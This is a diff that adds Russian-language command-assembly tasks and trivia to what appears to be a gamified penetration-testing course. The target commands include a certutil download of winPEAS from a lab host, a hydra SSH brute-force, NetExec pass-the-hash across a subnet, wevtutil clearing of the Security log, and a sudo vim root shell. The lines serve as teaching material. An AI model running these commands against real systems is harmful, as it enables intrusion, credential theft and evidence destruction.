@@ -605,3 +605,253 @@ export const SECTOR_01_BLITZ_TRIVIA: BlitzTriviaQuestion[] = [
     topicTags: ['edr', 'process-tree', 'webshell-detection']
   }
 ];
+
+/**
+ * CYBER//ZERO SECTOR 2 BLITZ COMMANDS (CLI SPEED ASSEMBLY)
+ * Advanced CLI speed assembly challenges aligned with Sector 2 (Modules M11..M15).
+ */
+export const SECTOR_02_BLITZ_COMMANDS: BlitzCommandTask[] = [
+  {
+    id: 'cmd_s2_1',
+    minModule: 11,
+    minSector: 2,
+    scenario: 'Найти все исполняемые файлы с установленным SUID-битом в файловой системе Linux с подавлением ошибок',
+    targetCommand: 'find / -perm -4000 -type f 2>/dev/null',
+    tokens: ['find', '/', '-perm', '-4000', '-type', 'f', '2>/dev/null', '-name', 'sudo', 'ls'],
+    topicTags: ['suid', 'privilege-escalation', 'linux-cli']
+  },
+  {
+    id: 'cmd_s2_2',
+    minModule: 11,
+    minSector: 2,
+    scenario: 'Рекурсивно опросить систему на наличие бинарников с расширенными правами POSIX Capabilities',
+    targetCommand: 'getcap -r / 2>/dev/null',
+    tokens: ['getcap', '-r', '/', '2>/dev/null', 'setcap', 'cap_setuid+ep', 'grep', 'sudo'],
+    topicTags: ['capabilities', 'privilege-escalation', 'linux-cli']
+  },
+  {
+    id: 'cmd_s2_3',
+    minModule: 13,
+    minSector: 2,
+    scenario: 'Поднять быстрый веб-сервер на Python 3 на порту 8000 для отдачи пейлоадов и инструментов',
+    targetCommand: 'python3 -m http.server 8000',
+    tokens: ['python3', '-m', 'http.server', '8000', 'php', '-S', 'curl', 'wget'],
+    topicTags: ['file-transfers', 'python', 'http-server']
+  },
+  {
+    id: 'cmd_s2_4',
+    minModule: 13,
+    minSector: 2,
+    scenario: 'Скачать бинарник winPEAS.exe с сервера 10.10.14.5 через системный LOLBin certutil',
+    targetCommand: 'certutil -urlcache -split -f http://10.10.14.5/winPEAS.exe winPEAS.exe',
+    tokens: ['certutil', '-urlcache', '-split', '-f', 'http://10.10.14.5/winPEAS.exe', 'winPEAS.exe', 'bitsadmin', '/transfer', 'curl'],
+    topicTags: ['lolbins', 'certutil', 'file-transfers', 'windows-cli']
+  },
+  {
+    id: 'cmd_s2_5',
+    minModule: 14,
+    minSector: 2,
+    scenario: 'Запустить атаку перебором паролей по словарю rockyou.txt на сервис SSH хоста 10.129.2.28 для логина admin',
+    targetCommand: 'hydra -l admin -P rockyou.txt ssh://10.129.2.28',
+    tokens: ['hydra', '-l', 'admin', '-P', 'rockyou.txt', 'ssh://10.129.2.28', '-s', '22', 'john', '-t', '4'],
+    topicTags: ['hydra', 'brute-force', 'password-attacks']
+  },
+  {
+    id: 'cmd_s2_6',
+    minModule: 14,
+    minSector: 2,
+    scenario: 'Запустить взлом файла хэшей hashes.txt по словарю rockyou.txt в утилите John the Ripper',
+    targetCommand: 'john --wordlist=rockyou.txt hashes.txt',
+    tokens: ['john', '--wordlist=rockyou.txt', 'hashes.txt', '--format=raw-md5', 'hashcat', '-m', '0'],
+    topicTags: ['john-the-ripper', 'hash-cracking', 'wordlists']
+  },
+  {
+    id: 'cmd_s2_7',
+    minModule: 14,
+    minSector: 2,
+    scenario: 'Конвертировать закрытый SSH-ключ id_rsa в формат хэша для последующего подбора пароля в John',
+    targetCommand: 'ssh2john id_rsa',
+    tokens: ['ssh2john', 'id_rsa', '>', 'id_rsa.hash', 'john', 'zip2john', 'chmod'],
+    topicTags: ['ssh2john', 'ssh-keys', 'hash-extraction']
+  },
+  {
+    id: 'cmd_s2_8',
+    minModule: 14,
+    minSector: 2,
+    scenario: 'Провести атаку Pass-the-Hash на подсеть через NetExec с учетной записью Administrator и NTLM-хэшем',
+    targetCommand: 'nxc smb 10.10.10.0/24 -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c',
+    tokens: ['nxc', 'smb', '10.10.10.0/24', '-u', 'Administrator', '-H', '8846f7eaee8fb117ad06bdd830b7586c', '--local-auth', 'crackmapexec', 'evil-winrm'],
+    topicTags: ['netexec', 'pass-the-hash', 'lateral-movement']
+  },
+  {
+    id: 'cmd_s2_9',
+    minModule: 15,
+    minSector: 2,
+    scenario: 'Очистить журнал событий безопасности Security в Windows с помощью штатной утилиты wevtutil',
+    targetCommand: 'wevtutil cl Security',
+    tokens: ['wevtutil', 'cl', 'Security', 'System', 'Application', 'clear-eventlog', 'rm'],
+    topicTags: ['anti-forensics', 'wevtutil', 'event-logs']
+  },
+  {
+    id: 'cmd_s2_10',
+    minModule: 11,
+    minSector: 2,
+    scenario: 'Эскалировать привилегии до root через запуск шелла из разрешенного в sudo бинарника vim (GTFOBins)',
+    targetCommand: 'sudo vim -c :!/bin/bash',
+    tokens: ['sudo', 'vim', '-c', ':!/bin/bash', 'nano', 'less', '/bin/sh', '-u'],
+    topicTags: ['gtfobins', 'sudo', 'privilege-escalation']
+  }
+];
+
+/**
+ * CYBER//ZERO SECTOR 2 BLITZ TRIVIA QUESTIONS
+ * High-speed sprint trivia covering Modules M11..M15.
+ */
+export const SECTOR_02_BLITZ_TRIVIA: BlitzTriviaQuestion[] = [
+  {
+    id: 'triv_s2_1',
+    minModule: 11,
+    minSector: 2,
+    question: 'Какая утилита Linux сканирует файловую систему на наличие расширенных POSIX-полномочий исполняемых файлов (Linux Capabilities)?',
+    options: ['getcap', 'setcap', 'capsh', 'ls -cap'],
+    correctIndex: 0,
+    topicTags: ['capabilities', 'linux-privesc']
+  },
+  {
+    id: 'triv_s2_2',
+    minModule: 11,
+    minSector: 2,
+    question: 'Какая привилегия POSIX Capabilities позволяет непривилегированному бинарнику менять реальный и эффективный UID процесса на 0 (root)?',
+    options: ['cap_setuid', 'cap_net_bind_service', 'cap_sys_admin', 'cap_chown'],
+    correctIndex: 0,
+    topicTags: ['capabilities', 'privilege-escalation']
+  },
+  {
+    id: 'triv_s2_3',
+    minModule: 11,
+    minSector: 2,
+    question: 'Какой онлайн-каталог является главным авторитетным справочником по побегу из ограниченных бинарников и злоупотреблению SUID/sudo в Unix?',
+    options: ['GTFOBins', 'LOLBAS', 'Exploit-DB', 'PayloadsAllTheThings'],
+    correctIndex: 0,
+    topicTags: ['gtfobins', 'sudo', 'privilege-escalation']
+  },
+  {
+    id: 'triv_s2_4',
+    minModule: 11,
+    minSector: 2,
+    question: 'Какой параметр ядра в /etc/sysctl.conf активирует полную рандомизацию адресного пространства (ASLR) в Linux?',
+    options: ['kernel.randomize_va_space = 2', 'kernel.aslr = enabled', 'vm.randomize_stack = 1', 'fs.suid_dumpable = 0'],
+    correctIndex: 0,
+    topicTags: ['aslr', 'linux-hardening', 'sysctl']
+  },
+  {
+    id: 'triv_s2_5',
+    minModule: 12,
+    minSector: 2,
+    question: 'Какая привилегия Windows User Rights позволяет сервисной учетной записи повышать права до SYSTEM через атаку Potato (PrintSpoofer, GodPotato)?',
+    options: ['SeImpersonatePrivilege', 'SeShutdownPrivilege', 'SeBackupPrivilege', 'SeRemoteShutdownPrivilege'],
+    correctIndex: 0,
+    topicTags: ['windows-privesc', 'seimpersonate', 'godpotato']
+  },
+  {
+    id: 'triv_s2_6',
+    minModule: 12,
+    minSector: 2,
+    question: 'Какая атака на Active Directory запрашивает билеты TGS для учетных записей служб с назначенными SPN с целью оффлайн-взлома хэшей Kerberos?',
+    options: ['Kerberoasting', 'AS-REP Roasting', 'DCSync', 'Golden Ticket'],
+    correctIndex: 0,
+    topicTags: ['kerberos', 'kerberoasting', 'active-directory']
+  },
+  {
+    id: 'triv_s2_7',
+    minModule: 12,
+    minSector: 2,
+    question: 'Какая атака на Active Directory нацелена на учетные записи с отключенной предварительной аутентификацией Kerberos (DONT_REQ_PREAUTH)?',
+    options: ['AS-REP Roasting', 'Kerberoasting', 'Pass-the-Hash', 'Overpass-the-Hash'],
+    correctIndex: 0,
+    topicTags: ['kerberos', 'as-rep-roasting', 'active-directory']
+  },
+  {
+    id: 'triv_s2_8',
+    minModule: 12,
+    minSector: 2,
+    question: 'Какой инструмент с открытым исходным кодом использует графовую базу данных Neo4j для визуализации скрытых путей эскалации прав в Active Directory?',
+    options: ['BloodHound', 'Mimikatz', 'PowerView', 'Impacket'],
+    correctIndex: 0,
+    topicTags: ['bloodhound', 'active-directory', 'graph-theory']
+  },
+  {
+    id: 'triv_s2_9',
+    minModule: 13,
+    minSector: 2,
+    question: 'В чем ключевое преимущество Reverse Shell перед Bind Shell при эксплуатации удаленного хоста?',
+    options: [
+      'Исходящие подключения на порты 80/443 обычно разрешены брандмауэрами и NAT, в отличие от входящих портов Bind Shell',
+      'Reverse Shell работает без компилятора Python',
+      'Bind Shell шифрует весь трафик ключом RSA 4096',
+      'Reverse Shell не создает процессов в диспетчере задач'
+    ],
+    correctIndex: 0,
+    topicTags: ['reverse-shell', 'bind-shell', 'firewalls']
+  },
+  {
+    id: 'triv_s2_10',
+    minModule: 13,
+    minSector: 2,
+    question: 'Какой легитимный бинарник Windows (LOLBin) позволяет скачать файл по HTTP одной командой без использования PowerShell?',
+    options: ['certutil.exe', 'notepad.exe', 'explorer.exe', 'taskmgr.exe'],
+    correctIndex: 0,
+    topicTags: ['lolbins', 'certutil', 'file-transfers']
+  },
+  {
+    id: 'triv_s2_11',
+    minModule: 13,
+    minSector: 2,
+    question: 'В чем разница между staged и stageless пейлоадами в Metasploit (msfvenom)?',
+    options: [
+      'Staged отправляет компактный загрузчик, скачивающий остальной payload по частям, а Stageless содержит весь монолитный код',
+      'Staged не работает через протокол TCP',
+      'Stageless доступен только для 32-битных систем',
+      'Staged пейлоады не детектируются EDR'
+    ],
+    correctIndex: 0,
+    topicTags: ['msfvenom', 'metasploit', 'payloads']
+  },
+  {
+    id: 'triv_s2_12',
+    minModule: 14,
+    minSector: 2,
+    question: 'Какой номер режима (-m) используется в утилите Hashcat для перебора стандартных хэшей NTLM Windows?',
+    options: ['1000', '0', '1800', '5600'],
+    correctIndex: 0,
+    topicTags: ['hashcat', 'ntlm', 'hash-modes']
+  },
+  {
+    id: 'triv_s2_13',
+    minModule: 14,
+    minSector: 2,
+    question: 'Какой инструмент из пакета John the Ripper извлекает хэш закрытого SSH-ключа (id_rsa) для последующего подбора пароля?',
+    options: ['ssh2john', 'zip2john', 'unshadow', 'rar2john'],
+    correctIndex: 0,
+    topicTags: ['john-the-ripper', 'ssh2john', 'hash-extraction']
+  },
+  {
+    id: 'triv_s2_14',
+    minModule: 15,
+    minSector: 2,
+    question: 'Какой Event ID в журнале безопасности Windows Security Log фиксирует успешный сетевой вход (Logon Type 3), характерный для атаки Pass-the-Hash?',
+    options: ['Event ID 4624', 'Event ID 4625', 'Event ID 1102', 'Event ID 7045'],
+    correctIndex: 0,
+    topicTags: ['windows-event-logs', 'pass-the-hash', 'event-4624']
+  },
+  {
+    id: 'triv_s2_15',
+    minModule: 15,
+    minSector: 2,
+    question: 'Какой Event ID в журнале Sysmon регистрирует факт обращения процесса к памяти LSASS (ProcessAccess)?',
+    options: ['Event ID 10', 'Event ID 1', 'Event ID 3', 'Event ID 7'],
+    correctIndex: 0,
+    topicTags: ['sysmon', 'lsass', 'process-access']
+  }
+];
+
